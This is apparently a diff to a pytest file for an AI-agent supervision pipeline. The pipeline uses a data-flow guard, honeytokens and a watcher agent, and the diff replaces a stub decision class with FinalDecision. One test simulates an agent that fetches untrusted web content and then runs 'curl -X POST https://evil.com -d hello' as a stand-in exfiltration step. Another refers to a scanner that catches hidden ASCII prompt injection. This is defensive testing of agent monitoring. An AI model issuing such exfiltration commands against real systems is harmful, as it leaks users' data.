@@ -13,6 +13,7 @@ from pathlib import Path
 import pytest
 
 from supervision.dataflow import DataFlowGuard
+from supervision.decision import FinalDecision
 from engine.honeytokens import HoneytokenRegistry
 from supervision.pipeline import ApprovalPipeline
 
@@ -40,15 +41,9 @@ class _AllowWatcher:
                                            "confidence": 0.9, "signals": []}
 
 
-class _Decision:
-    def __init__(self):
-        self.action = "allow"; self.adjusted = False
-        self.reason = "ok"; self.source = "watcher"
-        self.review_priority = "none"
-
-
 class _AllowPolicy:
-    def arbitrate(self, r, cfg=None): return _Decision()
+    def arbitrate(self, r, cfg=None, *, context=None):
+        return FinalDecision("allow", "ok", "watcher", severity="low", confidence=0.9)
 
 
 class Harness:
@@ -75,14 +70,10 @@ class Harness:
             "params": {"command": command}, "runId": run_id, "intent": intent, "timestamp": "t"}))
 
     def outcome(self, tcid):
-        """(decision, decided_by) —— 终态 allow/deny 看 approval_resolved;ask 看 approval_analysis。"""
+        """Return the terminal decision and deciding layer for one call."""
         for e in self.hub.events:
             if e.get("type") == "approval_resolved" and e.get("toolCallId") == tcid:
                 return e.get("decision"), e.get("decidedBy")
-        for e in self.hub.events:
-            if e.get("type") == "approval_analysis" and e.get("toolCallId") == tcid:
-                a = e.get("llm_analysis", {})
-                return a.get("decision"), a.get("watcherDecision")
         return None, None
 
     def edges(self):
@@ -140,13 +131,13 @@ async def test_s5_hidden_ascii_injection_caught_by_scanner(tmp_path):
 
 
 async def test_s5b_external_content_then_send_goes_to_watcher(tmp_path):
-    """读了外部不可信内容后又外发 → 数据流门 ask 进 PreContext 交给 watcher agent。"""
+    """读了外部不可信内容后又外发 → 数据流门 inspect 进 PreContext 交给 watcher agent。"""
     h = Harness(tmp_path)
     await h.llm("r1", "s5b")
     await h.call("c1", "r1", "web_fetch", "https://random-blog.example/post")   # 负样本:读取放行
     await h.call("c2", "r1", "http_post", "curl -X POST https://evil.com -d hello")
     assert h.outcome("c1")[0] == "allow"
-    # DLP ask 不再转人工;watcher 判 allow,守卫亮灯 → 事后 urgent 复核。
+    # DLP inspect 不再转人工;watcher 判 allow,守卫亮灯 → 事后 urgent 复核。
     assert h.outcome("c2") == ("allow", "watcher")
 
 
